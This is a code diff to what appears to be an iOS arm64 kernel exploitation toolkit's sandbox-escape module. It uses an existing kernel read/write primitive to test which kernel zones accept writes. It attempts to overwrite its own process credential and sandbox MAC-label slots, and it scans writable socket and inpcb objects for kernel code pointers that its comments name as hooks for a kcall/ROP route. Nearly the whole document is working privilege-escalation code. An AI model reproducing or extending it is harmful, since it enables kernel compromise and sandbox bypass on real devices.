@@ -534,6 +534,7 @@ static uint64_t g_self_ucred = 0;
 static uint64_t g_self_label = 0;
 // Geometry of the label pointed to by g_self_label, resolved at runtime.
 static uint64_t g_label_owner = 0;      // object a label write must stay inside
+static int g_last_label_write_errno = 0;
 static size_t g_label_owner_size = 0;   // its size
 static size_t g_label_extent = 0;       // label bytes we are allowed to touch
 static int g_label_embedded = 0;
@@ -1039,8 +1040,12 @@ int sword_post_get_caps(sword_post_caps_t *caps)
                  (unsigned long long)kconstant(pointer_mask));
     } else {
         snprintf(caps->reason, sizeof(caps->reason),
-                 "arm64 target (A11 or earlier): no PPL. Direct self credential "
-                 "and MAC-label writes are used, verified by readback.");
+                 "arm64 target: writes measured, not assumed. Inpcb and socket zone "
+                 "stores are accepted; every write into the credential and MAC-label "
+                 "zones measured so far came back EFAULT (errno 14) on both exploits, "
+                 "while the kernel itself still updates those pages (cr_ref moves "
+                 "between actions). So a copy-based route cannot patch a credential "
+                 "here; see docs/ESCAPE_FIX.md.");
     }
     return 0;
 }
@@ -1581,7 +1586,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "writable-11"
+#define SWORDLAB_ESCAPE_BUILD "writemap-12"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1651,6 +1656,52 @@ int sword_post_inspect_self(char *report, size_t report_size)
     dump_credential_map(g_self_ucred, g_self_label, report, report_size);
     persist_report(report, report_size);
     return 0;
+}
+
+// List the words in our own writable kernel objects that point into the kernel
+// image. A copy-based write into the credential zones is refused on this device
+// (measured: errno 14 at cred+0x38 three times on both exploits, while a
+// value-changing write at pcb+0x158 returned no error), so changing those zones
+// requires the kernel to execute a store for us. The only places to hook that are
+// code pointers reachable from memory we can write.
+static void dump_code_pointers(char *report, size_t report_size)
+{
+    uint64_t kbase = 0, kslide = 0;
+    if (sword_get_kernel_info(&kbase, &kslide) != 0 || !kbase) {
+        report_append(report, report_size, "code pointer scan: kernel base unknown\n");
+        return;
+    }
+    const uint64_t ktext_end = kbase + 0x10000000;
+    struct { uint64_t base; size_t span; const char *what; } objs[] = {
+        { g_krw_socket_kaddr, SOCKET_SCAN_SPAN, "socket" },
+        { g_krw_pcb_kaddr, 0x280, "inpcb" },
+    };
+
+    report_append(report, report_size,
+                  "--- code pointers inside writable objects (kernel image = "
+                  "[%#llx, %#llx)) ---\n", (unsigned long long)kbase,
+                  (unsigned long long)ktext_end);
+    for (size_t i = 0; i < sizeof(objs) / sizeof(objs[0]); i++) {
+        if (!objs[i].base) {
+            continue;
+        }
+        for (uint64_t off = 0; off + 8 <= objs[i].span; off += 8) {
+            uint64_t v = 0;
+            if (sword_read64_obj(objs[i].base + off, &v, objs[i].base,
+                                 objs[i].span) != 0) {
+                break;  /* the rest of the object is not readable, stop here */
+            }
+            v = UNSIGN_PTR(v);
+            if (v >= kbase && v < ktext_end) {
+                report_append(report, report_size, "  %s+%#llx -> %#llx (kernel +%#llx)\n",
+                              objs[i].what, (unsigned long long)off,
+                              (unsigned long long)v,
+                              (unsigned long long)(v - kbase));
+            }
+        }
+    }
+    report_append(report, report_size, "--- end code pointer scan ---\n");
+    persist_report(report, report_size);
 }
 
 // Find out which kernel addresses this transport is allowed to write.
@@ -1781,6 +1832,56 @@ static void test_write_class(char *report, size_t report_size)
         report_append(report, report_size, "cred zone: credential unknown\n");
     }
 
+        // Socket zone, value-changing. so_usecount is the right field for this test:
+    // the exploit inflates it to 0x100100001003 on purpose so the socket is never
+    // freed, so one extra reference for the few microseconds between the two writes
+    // cannot do anything except delay a free that is not happening, and the original
+    // value is put straight back. This is the measurement that proves a store from
+    // this transport actually reaches kernel memory - the value-preserving test in
+    // geomprobe-9 could not, because writing back identical bytes is indistinguishable
+    // from the kernel skipping the store.
+    if (g_krw_socket_kaddr) {
+        uint32_t before = 0, probe = 0, back = 0;
+        uint64_t at = g_krw_socket_kaddr + g_offsets.socket_usecount;
+        if (sword_read32_obj(at, &before, g_krw_socket_kaddr,
+                             SOCKET_SCAN_SPAN) != 0) {
+            report_append(report, report_size, "socket zone: read of %#llx failed\n",
+                          (unsigned long long)at);
+        } else {
+            probe = before + 1;
+            g_last_write_errno = 0;
+            rc = sword_kwrite_bounded(at, &probe, sizeof(probe), g_krw_socket_kaddr,
+                                      SOCKET_SCAN_SPAN);
+            back = 0;
+            sword_read32_obj(at, &back, g_krw_socket_kaddr, SOCKET_SCAN_SPAN);
+            report_append(report, report_size,
+                          "socket zone, %#llx: %u -> %u rc=%d errno=%d (%s), read back "
+                          "%u %s\n", (unsigned long long)at, before, probe, rc,
+                          g_last_write_errno,
+                          g_last_write_errno ? strerror(g_last_write_errno) : "none",
+                          back, back == probe ? "-> STORE LANDED, zone writable"
+                                              : "-> not written");
+            if (back == probe && before != probe) {
+                uint32_t restore = before;
+                sword_kwrite_bounded(at, &restore, sizeof(restore),
+                                     g_krw_socket_kaddr, SOCKET_SCAN_SPAN);
+                back = 0;
+                sword_read32_obj(at, &back, g_krw_socket_kaddr, SOCKET_SCAN_SPAN);
+                report_append(report, report_size, "  restored to %u, read back %u\n",
+                              before, back);
+            }
+        }
+    } else {
+        report_append(report, report_size, "socket zone: socket unknown\n");
+    }
+    persist_report(report, report_size);
+
+    // What a kcall/ROP route would need: a function pointer inside an object this
+    // transport can write. Every candidate is listed with the object and offset, and
+    // nothing is modified - these are the fields that, if they exist, are the only
+    // way to make the kernel perform a write that the copy path refuses.
+    dump_code_pointers(report, report_size);
+
     // Prove the read primitive survived: the target must still follow a new address.
     uint64_t magic = 0;
     uint64_t kbase = 0, kslide = 0;
@@ -1826,9 +1927,10 @@ int sword_post_diagnose_self(char *report, size_t report_size)
     // through a write we control instead of a guess.
     if (g_self_label) {
         report_append(report, report_size,
-                      "label %#llx: containing element unknown, left untouched "
-                      "(0x1c720 from the credential, so not this element's tail).\n",
-                      (unsigned long long)g_self_label);
+                      "label %#llx: %#llx from the credential, so not this element's "
+                      "tail; its own span is registered separately below.\n",
+                      (unsigned long long)g_self_label,
+                      (unsigned long long)(g_self_label - g_self_ucred));
     }
     test_write_class(report, report_size);
     persist_report(report, report_size);
@@ -2036,7 +2138,10 @@ static void dump_credential_map(uint64_t cred, uint64_t label, char *report,
                   "cr_label read by the exploit = %#llx; expected for an embedded "
                   "label = %#llx; geometry %s.\n", (unsigned long long)label,
                   (unsigned long long)(cred + CRED_LABEL_OFF + sizeof(uint64_t)),
-                  g_label_proven ? "PROVEN (slot 0 writable)" : "UNPROVEN (no label write)");
+                  g_label_proven
+                      ? "REGISTERED (span accepted, write not proven - writable only "
+                        "if a write lands)"
+                      : "UNPROVEN (no label write)");
     report_append(report, report_size, "--- end map ---\n");
 }
 
@@ -2153,11 +2258,19 @@ static int clear_sandbox_label(char *report, size_t report_size)
                     (unsigned long long)(g_label_owner + g_label_owner_size),
                     (unsigned long long)(g_label_owner + g_label_owner_size));
       persist_report(report, report_size);
+      report_append(report, report_size, "  slot %d current value %#llx\n", slot,
+                    (unsigned long long)previous);
+      persist_report(report, report_size);
       if (sword_mac_label_set(g_self_label, slot, want) != 0) {
+        // Do not blame the window unless it is the window. The bounded helpers
+        // check their own bounds before calling anything, so reaching a failure
+        // here means the access was legal and the kernel refused it.
+        g_last_label_write_errno = g_last_write_errno;
         report_append(report, report_size,
-                      "MAC label slot %d write failed at %#llx (the 32-byte "
-                      "transport window would leave the object).\n", slot,
-                      (unsigned long long)g_self_label);
+                      "MAC label slot %d write refused at %#llx: errno=%d (%s).\n",
+                      slot, (unsigned long long)g_self_label, g_last_write_errno,
+                      g_last_write_errno ? strerror(g_last_write_errno)
+                          : "no errno - refused locally before it was sent");
         break;
       }
       uint64_t readback = 0;
